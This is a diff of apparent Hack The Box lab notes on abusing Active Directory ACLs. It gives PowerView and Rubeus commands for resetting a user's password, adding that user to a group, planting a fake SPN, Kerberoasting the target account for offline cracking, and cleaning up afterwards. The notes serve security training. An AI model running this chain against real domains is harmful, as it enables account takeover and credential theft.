@@ -1,5 +1,6 @@
 Abusing ACLs
 
+Steps:1
 Creating a PSCredential Object -
 
 PS C:\htb> $SecPassword = ConvertTo-SecureString '<PASSWORD HERE>' -AsPlainText -Force
@@ -15,6 +16,113 @@ PS C:\htb> Set-DomainUserPassword -Identity damundsen -AccountPassword $damundse
 VERBOSE: [Get-PrincipalContext] Using alternate credentials
 VERBOSE: [Set-DomainUserPassword] Attempting to set the password for user 'damundsen'
 VERBOSE: [Set-DomainUserPassword] Password for user 'damundsen' successfully reset
+
+
+Steps:2
+we can use the Add-DomainGroupMember function to add ourselves to the target group. We can first confirm that our user is not a member of the target group. This could also be done from a Linux host using the pth-toolkit.
+-> Adding damundsen to the Help Desk Level 1 Group
+PS C:\htb> Get-ADGroup -Identity "Help Desk Level 1" -Properties * | Select -ExpandProperty Members
+
+Steps:3
+PS C:\htb> Add-DomainGroupMember -Identity 'Help Desk Level 1' -Members 'damundsen' -Credential $Cred2 -Verbose
+
+Steps:4
+Confirming damundsen was Added to the Group
+PS C:\htb> Get-DomainGroupMember -Identity "Help Desk Level 1" | Select MemberName
+MemberName
+----------
+busucher
+spergazed
+
+<SNIP>
+
+damundsen
+dpayne
+
+Steps:5
+GenericAll -> to set SPN and Perform Kerberoasting attack on the target user.
+
+Creating a Fake SPN
+PS C:\htb> Set-DomainObject -Credential $Cred2 -Identity adunn -SET @{serviceprincipalname='notahacker/LEGIT'} -Verbose
+
+Steps:6
+If this worked, we should be able to Kerberoast the user using any number of methods and obtain the hash for offline cracking. Let's do this with Rubeus.
+
+Kerberoasting with Rubeus:
+PS C:\htb> .\Rubeus.exe kerberoast /user:adunn /nowrap
+
+After all attack done then remove the Fake SPN:
+Steps:1
+Removing the Fake SPN from adunn's Account
+PS C:\htb> Set-DomainObject -Credential $Cred2 -Identity adunn -Clear serviceprincipalname -Verbose
+
+VERBOSE: [Get-Domain] Using alternate credentials for Get-Domain
+VERBOSE: [Get-Domain] Extracted domain 'INLANEFREIGHT' from -Credential
+VERBOSE: [Get-DomainSearcher] search base: LDAP://ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL/DC=INLANEFREIGHT,DC=LOCAL
+VERBOSE: [Get-DomainSearcher] Using alternate credentials for LDAP connection
+VERBOSE: [Get-DomainObject] Get-DomainObject filter string:
+(&(|(|(samAccountName=adunn)(name=adunn)(displayname=adunn))))
+VERBOSE: [Set-DomainObject] Clearing 'serviceprincipalname' for object 'adunn'
+
+Steps:2
+Next, we'll remove the user from the group using the Remove-DomainGroupMember function.
+
+PS C:\htb> Remove-DomainGroupMember -Identity "Help Desk Level 1" -Members 'damundsen' -Credential $Cred2 -Verbose
+
+VERBOSE: [Get-PrincipalContext] Using alternate credentials
+VERBOSE: [Remove-DomainGroupMember] Removing member 'damundsen' from group 'Help Desk Level 1'
+True
+
+Steps:3
+Confirming damundsen was Removed from the Group
+PS C:\htb> Get-DomainGroupMember -Identity "Help Desk Level 1" | Select MemberName |? {$_.MemberName -eq 'damundsen'} -Verbose
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
